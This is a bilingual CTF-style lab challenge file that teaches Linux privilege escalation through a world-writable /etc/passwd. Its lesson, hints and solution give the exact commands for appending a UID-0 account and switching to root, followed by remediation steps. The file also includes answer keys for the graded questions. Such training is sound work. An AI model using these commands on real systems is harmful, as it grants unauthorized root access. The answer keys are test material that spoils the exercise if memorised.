@@ -1,0 +1,235 @@
+id: pe07-passwd
+path: privesc
+area: privesc
+level: facile
+score: 4
+order: 7
+tags: [privesc, writable-passwd, file-permissions, misconfiguration]
+guides: [linux-base, privesc-linux, report]
+cwes: [732]
+title: {it: "PE07 · Da utente a root con /etc/passwd scrivibile", en: "PE07 · From user to root via a writable /etc/passwd"}
+summary:
+  it: "Il file /etc/passwd è scrivibile da tutti (0666). Aggiungi una riga con un account UID 0 e una password che scegli tu, poi fai `su` su quell'account e sei root."
+  en: "The /etc/passwd file is world-writable (0666). Append a line for a UID-0 account with a password you choose, then `su` into it and you are root."
+lesson:
+  it: |
+    ## A cosa serve /etc/passwd
+    `/etc/passwd` è l'elenco degli account del sistema. Ogni riga ha sette campi separati da `:`
+    ```
+    nome:password:UID:GID:commento:home:shell
+    ```
+    Il campo **UID** decide i privilegi: **UID 0 è root**. Il secondo campo è la password: oggi di
+    solito contiene `x`, che rinvia a `/etc/shadow`, ma se vi si mette **direttamente un hash** (non `x`)
+    il sistema (PAM, `pam_unix`) lo accetta e lo usa per l'autenticazione.
+
+    ## Il difetto: permessi sbagliati su una risorsa critica
+    `/etc/passwd` deve essere **leggibile da tutti ma scrivibile solo da root** (`0644 root:root`).
+    Se per errore diventa **scrivibile da tutti** (`0666`), qualsiasi utente può **aggiungere una riga**.
+    E se la riga che aggiunge ha **UID 0** e una password che conosce, si è appena creato un account root
+    su misura. È il classico CWE-732 *Incorrect Permission Assignment for a Critical Resource*.
+
+    ## L'attacco in tre mosse
+    1. **Genera un hash** di una password che scegli tu (nessuna password da indovinare):
+       ```
+       openssl passwd -6 -salt xyz Password123
+       ```
+       `-6` produce un hash SHA-512 nel formato `$6$...` che `/etc/passwd` accetta.
+    2. **Aggiungi la riga UID 0** in coda a `/etc/passwd` (possibile perché è 0666):
+       ```
+       echo 'hacker:$6$xyz$...:0:0:hacker:/root:/bin/bash' >> /etc/passwd
+       ```
+    3. **Diventa root**:
+       ```
+       su - hacker         # password: Password123
+       id                  # uid=0(root)
+       cat /root/root.txt
+       ```
+
+    La guida *Privilege escalation Linux* mette i permessi dei file critici tra i primi controlli:
+    `ls -l /etc/passwd` è un colpo d'occhio che smaschera subito una configurazione del genere.
+  en: |
+    ## What /etc/passwd is for
+    `/etc/passwd` is the list of the system's accounts. Each line has seven `:`-separated fields:
+    ```
+    name:password:UID:GID:comment:home:shell
+    ```
+    The **UID** field decides privileges: **UID 0 is root**. The second field is the password: today it
+    usually holds `x`, which defers to `/etc/shadow`, but if you put **a hash directly** there (not `x`)
+    the system (PAM, `pam_unix`) accepts it and uses it for authentication.
+
+    ## The flaw: wrong permissions on a critical resource
+    `/etc/passwd` must be **readable by everyone but writable only by root** (`0644 root:root`).
+    If by mistake it becomes **world-writable** (`0666`), any user can **append a line**. And if the line
+    they append has **UID 0** and a password they know, they have just created a tailor-made root account.
+    This is the classic CWE-732 *Incorrect Permission Assignment for a Critical Resource*.
+
+    ## The attack in three moves
+    1. **Generate a hash** for a password you choose (no password to guess):
+       ```
+       openssl passwd -6 -salt xyz Password123
+       ```
+       `-6` produces a SHA-512 hash in the `$6$...` format that `/etc/passwd` accepts.
+    2. **Append the UID-0 line** to `/etc/passwd` (possible because it is 0666):
+       ```
+       echo 'hacker:$6$xyz$...:0:0:hacker:/root:/bin/bash' >> /etc/passwd
+       ```
+    3. **Become root**:
+       ```
+       su - hacker         # password: Password123
+       id                  # uid=0(root)
+       cat /root/root.txt
+       ```
+
+    The *Linux privilege escalation* guide puts critical-file permissions among its first checks:
+    `ls -l /etc/passwd` is a one-glance tell that exposes a configuration like this immediately.
+briefing:
+  it: |
+    Hai un accesso SSH di basso livello sul server gestionale della *Ditta Morandi*,
+    **10.66.37.10**, con le credenziali **utente / utente**.
+
+    Obiettivi:
+    1. leggi la flag dell'utente (`/home/utente/user.txt`);
+    2. un file di sistema critico è stato lasciato con i permessi sbagliati: sfruttalo per **diventare root**;
+    3. leggi la flag finale (`/root/root.txt`) e annota **quale file** era mal configurato e **perché**
+       quel permesso è catastrofico.
+  en: |
+    You have a low-level SSH access on *Ditta Morandi*'s management server, **10.66.37.10**, with the
+    credentials **utente / utente**.
+
+    Goals:
+    1. read the user flag (`/home/utente/user.txt`);
+    2. a critical system file was left with the wrong permissions: abuse it to **become root**;
+    3. read the final flag (`/root/root.txt`) and note **which file** was misconfigured and **why** that
+       permission is catastrophic.
+networks:
+  - {name: lan, subnet: 10.66.37.0/24, attacker: true}
+hosts:
+  - {name: box, build: box, hostname: box, ips: {lan: 10.66.37.10}, mem_mb: 64, cpus: 0.5}
+flags:
+  - {id: user, title: {it: "Accesso iniziale", en: "Initial access"}, points: 10, host: box, path: /home/utente/user.txt, owner: "utente:utente", mode: "0600"}
+  - {id: root, title: {it: "Root", en: "Root"}, points: 30, host: box, path: /root/root.txt, owner: "root:root", mode: "0600"}
+questions:
+  - {id: file, points: 5, prompt: {it: "Quale file di sistema era scrivibile da tutti e ti ha permesso di scalare i privilegi?", en: "Which system file was world-writable and let you escalate privileges?"}, answers: ["/etc/passwd", "etc/passwd", "passwd", "re:/?etc/passwd|passwd"]}
+  - {id: perche, points: 5, prompt: {it: "Perché un /etc/passwd scrivibile da tutti è catastrofico? (es. permesso 0666, aggiunta di una riga con UID 0)", en: "Why is a world-writable /etc/passwd catastrophic? (e.g. mode 0666, appending a UID-0 line)"}, answers: ["re:world.?writable|0666|uid.?0|root.?entry|append"]}
+  - {id: fix, points: 5, prompt: {it: "Qual è la correzione corretta per /etc/passwd?", en: "What is the correct fix for /etc/passwd?"}, answers: ["re:0644|root.?only|not.?writable|permission"]}
+hints:
+  - {cost: 3, text: {it: "Dopo l'accesso, controlla i permessi dei file critici: `ls -l /etc/passwd`. Dovrebbe essere `0644 root:root`. Qui è scrivibile da tutti (0666).", en: "After login, check the permissions of critical files: `ls -l /etc/passwd`. It should be `0644 root:root`. Here it is world-writable (0666)."}}
+  - {cost: 5, text: {it: "Se puoi scrivere su /etc/passwd, aggiungi un account con **UID 0** (quindi root) e un hash di password che generi tu, per esempio con `openssl passwd -6 -salt xyz Password123`.", en: "If you can write to /etc/passwd, append an account with **UID 0** (so, root) and a password hash you generate yourself, for example with `openssl passwd -6 -salt xyz Password123`."}}
+  - {cost: 8, text: {it: "Aggiungi la riga `hacker:$6$xyz$...:0:0:hacker:/root:/bin/bash` in coda a /etc/passwd, poi `su - hacker` con la password scelta: sei root. Infine `cat /root/root.txt`.", en: "Append the line `hacker:$6$xyz$...:0:0:hacker:/root:/bin/bash` to /etc/passwd, then `su - hacker` with the password you chose: you are root. Finally `cat /root/root.txt`."}}
+solution:
+  it: |
+    ## 1. Accesso iniziale
+    Dal terminale attaccante:
+    ```
+    ssh utente@10.66.37.10          # password: utente
+    cat ~/user.txt
+    cat ~/LEGGIMI.txt               # suggerisce di controllare i permessi di /etc/passwd
+    id                              # utente normale, nessun gruppo speciale
+    ```
+
+    ## 2. Trova la configurazione errata
+    Primo controllo della checklist privesc sui file critici:
+    ```
+    ls -l /etc/passwd
+    # -rw-rw-rw- 1 root root ... /etc/passwd   <-- 0666: scrivibile da TUTTI
+    ```
+    `/etc/passwd` dovrebbe essere `0644 root:root`. Qui è `0666`: qualsiasi utente può modificarlo.
+    Verifica che puoi scriverci davvero:
+    ```
+    test -w /etc/passwd && echo "scrivibile"
+    ```
+
+    ## 3. Prepara un account root su misura
+    Genera un hash SHA-512 di una password che scegli tu (nessuna password da indovinare). La `-salt`
+    fissa rende il risultato deterministico:
+    ```
+    openssl passwd -6 -salt xyz Password123
+    # -> $6$xyz$....  (copia l'intero hash)
+    ```
+
+    ## 4. Aggiungi la riga UID 0 e diventa root
+    Aggiungi in coda a `/etc/passwd` un account con **UID 0** e l'hash appena generato. Mettendo l'hash
+    **direttamente** nel secondo campo (invece di `x`), PAM lo usa senza passare da `/etc/shadow`:
+    ```
+    echo 'hacker:$6$xyz$<hash completo>:0:0:hacker:/root:/bin/bash' >> /etc/passwd
+    su - hacker                     # password: Password123
+    id                              # uid=0(root) gid=0(root)
+    cat /root/root.txt
+    ```
+    L'account `hacker` ha UID 0: una volta entrato con `su`, sei root e leggi la flag.
+
+    > Nota: `su` chiede la password su un **tty** (terminale). In SSH interattivo funziona subito.
+    > Per una verifica **senza tty** (come fa lo smoke) si controlla che l'hash scritto corrisponda
+    > alla password nota e che il campo UID sia 0: questo dimostra che il login root funzionerebbe.
+    > In alternativa si può creare un account **senza password** aggiungendo la riga a `/etc/passwd`
+    > *e* a `/etc/shadow` (anch'esso da controllare), ma la via pulita e deterministica è quella sopra.
+
+    ## Perché succede e come si corregge
+    - **Causa** — permesso errato su una risorsa critica (CWE-732 *Incorrect Permission Assignment for a
+      Critical Resource*): `/etc/passwd` world-writable (0666) permette a chiunque di aggiungere un
+      account **UID 0**. Il controllo degli UID 0 è l'unica barriera tra un utente e root, e qui cade.
+    - **Correzione**:
+      1. riportare i permessi corretti: `chmod 0644 /etc/passwd` e `chown root:root /etc/passwd`
+         (scrivibile **solo da root**, non da tutti);
+      2. verificare anche `/etc/shadow` (`0640 root:shadow`), `/etc/group`, `/etc/gshadow` e `/etc/sudoers`;
+      3. tenere gli hash in `/etc/shadow` (shadowing), non in `/etc/passwd`;
+      4. applicare il **minimo privilegio** e un audit periodico dei permessi dei file critici
+         (es. `find /etc -perm -o+w -type f`), così una regressione come questa viene colta subito.
+  en: |
+    ## 1. Initial access
+    From the attacker terminal:
+    ```
+    ssh utente@10.66.37.10          # password: utente
+    cat ~/user.txt
+    cat ~/LEGGIMI.txt               # suggests checking the permissions of /etc/passwd
+    id                              # a normal user, no special groups
+    ```
+
+    ## 2. Find the misconfiguration
+    First check of the privesc checklist on critical files:
+    ```
+    ls -l /etc/passwd
+    # -rw-rw-rw- 1 root root ... /etc/passwd   <-- 0666: world-WRITABLE
+    ```
+    `/etc/passwd` should be `0644 root:root`. Here it is `0666`: any user can modify it.
+    Confirm you can actually write to it:
+    ```
+    test -w /etc/passwd && echo "writable"
+    ```
+
+    ## 3. Prepare a tailor-made root account
+    Generate a SHA-512 hash of a password you choose (no password to guess). The fixed `-salt` makes the
+    result deterministic:
+    ```
+    openssl passwd -6 -salt xyz Password123
+    # -> $6$xyz$....  (copy the whole hash)
+    ```
+
+    ## 4. Append the UID-0 line and become root
+    Append to `/etc/passwd` an account with **UID 0** and the hash you just generated. By putting the hash
+    **directly** in the second field (instead of `x`), PAM uses it without going through `/etc/shadow`:
+    ```
+    echo 'hacker:$6$xyz$<full hash>:0:0:hacker:/root:/bin/bash' >> /etc/passwd
+    su - hacker                     # password: Password123
+    id                              # uid=0(root) gid=0(root)
+    cat /root/root.txt
+    ```
+    The `hacker` account has UID 0: once you log in with `su`, you are root and read the flag.
+
+    > Note: `su` reads the password from a **tty** (terminal). In interactive SSH it just works.
+    > For a **tty-free** check (like the smoke does) you verify that the written hash matches the known
+    > password and that the UID field is 0: this proves the root login would succeed. Alternatively you
+    > can create a **passwordless** account by adding the line to `/etc/passwd` *and* `/etc/shadow` (also
+    > worth checking), but the clean, deterministic path is the one above.
+
+    ## Why it happens and how to fix it
+    - **Cause** — wrong permission on a critical resource (CWE-732 *Incorrect Permission Assignment for a
+      Critical Resource*): a world-writable `/etc/passwd` (0666) lets anyone append a **UID-0** account.
+      The UID-0 check is the only barrier between a user and root, and here it falls.
+    - **Fix**:
+      1. restore the correct permissions: `chmod 0644 /etc/passwd` and `chown root:root /etc/passwd`
+         (writable by **root only**, not by everyone);
+      2. also check `/etc/shadow` (`0640 root:shadow`), `/etc/group`, `/etc/gshadow` and `/etc/sudoers`;
+      3. keep the hashes in `/etc/shadow` (shadowing), not in `/etc/passwd`;
+      4. apply **least privilege** and periodically audit the permissions of critical files
+         (e.g. `find /etc -perm -o+w -type f`), so a regression like this is caught at once.
